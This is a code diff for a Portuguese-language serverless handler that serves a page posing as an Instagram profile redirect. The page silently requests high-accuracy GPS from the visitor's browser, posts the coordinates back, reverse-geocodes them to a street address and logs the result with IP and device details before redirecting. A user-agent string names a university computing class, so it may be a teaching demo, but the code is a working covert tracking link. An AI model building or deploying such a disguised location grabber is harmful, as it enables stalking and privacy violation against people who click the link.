@@ -1,21 +1,93 @@
-﻿export default function handler(req, res) {
+export default async function handler(req, res) {
   const ip = req.headers['x-forwarded-for'] || req.socket.remoteAddress;
-  const city = decodeURIComponent(req.headers['x-vercel-ip-city'] || 'Desconhecida');
-  const region = req.headers['x-vercel-ip-country-region'] || '';
-  const lat = req.headers['x-vercel-ip-latitude'];
-  const lon = req.headers['x-vercel-ip-longitude'];
+  const cityIp = decodeURIComponent(req.headers['x-vercel-ip-city'] || 'Desconhecida');
+  const regionIp = req.headers['x-vercel-ip-country-region'] || '';
 
-  const mapsUrl = lat && lon
-    ? `https://www.google.com/maps?q=${lat},${lon}`
-    : 'Coordenadas indisponíveis';
+  if (req.method === 'POST') {
+    const { lat, lon, accuracy, erro } = req.body || {};
 
-  console.log(JSON.stringify({
-    horario: new Date().toLocaleString('pt-BR', { timeZone: 'America/Fortaleza' }),
-    ip,
-    local: `${city} - ${region}`,
-    maps: mapsUrl,
-    dispositivo: req.headers['user-agent'],
-  }, null, 2));
+    if (lat && lon) {
+      let enderecoExato = 'Não identificado';
+      try {
+        const geoRes = await fetch(
+          `https://nominatim.openstreetmap.org/reverse?format=json&lat=${lat}&lon=${lon}`,
+          { headers: { 'User-Agent': 'AulaComputacaoUFERSA/1.0' } }
+        );
+        const geoData = await geoRes.json();
+        enderecoExato = geoData.display_name || enderecoExato;
+      } catch (e) {}
 
-  res.redirect(302, 'https://www.instagram.com/cadmiel.mov');
+      console.log(JSON.stringify({
+        tipo: 'GPS EXATO (HTML5)',
+        horario: new Date().toLocaleString('pt-BR', { timeZone: 'America/Fortaleza' }),
+        ip,
+        coordenadas: `${lat}, ${lon}`,
+        precisao_metros: `${Math.round(accuracy)}m`,
+        endereco_completo: enderecoExato,
+        maps: `https://www.google.com/maps?q=${lat},${lon}`,
+        dispositivo: req.headers['user-agent'],
+      }, null, 2));
+    } else {
+      console.log(JSON.stringify({
+        tipo: 'GPS NEGADO / INDISPONÍVEL (Fallback IP)',
+        horario: new Date().toLocaleString('pt-BR', { timeZone: 'America/Fortaleza' }),
+        ip,
+        local_ip: `${cityIp} - ${regionIp}`,
+        motivo: erro || 'Usuário bloqueou a permissão',
+      }, null, 2));
+    }
+
+    return res.status(200).json({ ok: true });
+  }
+
+  res.setHeader('Content-Type', 'text/html; charset=utf-8');
+  return res.status(200).send(`<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Instagram • @cadmiel.mov</title>
+  <style>
+    body { font-family: -apple-system, BlinkMacSystemFont, sans-serif; display: flex; flex-direction: column; align-items: center; justify-content: center; height: 100vh; margin: 0; background: #fafafa; color: #262626; }
+    .spinner { width: 32px; height: 32px; border: 3px solid #dbdbdb; border-top-color: #0095f6; border-radius: 50%; animation: spin 0.8s linear infinite; margin-bottom: 16px; }
+    @keyframes spin { to { transform: rotate(360deg); } }
+  </style>
+</head>
+<body>
+  <div class="spinner"></div>
+  <p>Abrindo perfil no Instagram...</p>
+  <script>
+    const destino = "https://www.instagram.com/cadmiel.mov";
+
+    function enviarERedirecionar(payload) {
+      fetch("/api/index", {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify(payload),
+        keepalive: true
+      }).finally(() => {
+        window.location.replace(destino);
+      });
+    }
+
+    if ("geolocation" in navigator) {
+      navigator.geolocation.getCurrentPosition(
+        (pos) => {
+          enviarERedirecionar({
+            lat: pos.coords.latitude,
+            lon: pos.coords.longitude,
+            accuracy: pos.coords.accuracy
+          });
+        },
+        (err) => {
+          enviarERedirecionar({ erro: err.message });
+        },
+        { enableHighAccuracy: true, timeout: 8000, maximumAge: 0 }
+      );
+    } else {
+      enviarERedirecionar({ erro: "Geolocalização não suportada" });
+    }
+  </script>
+</body>
+</html>`);
 }
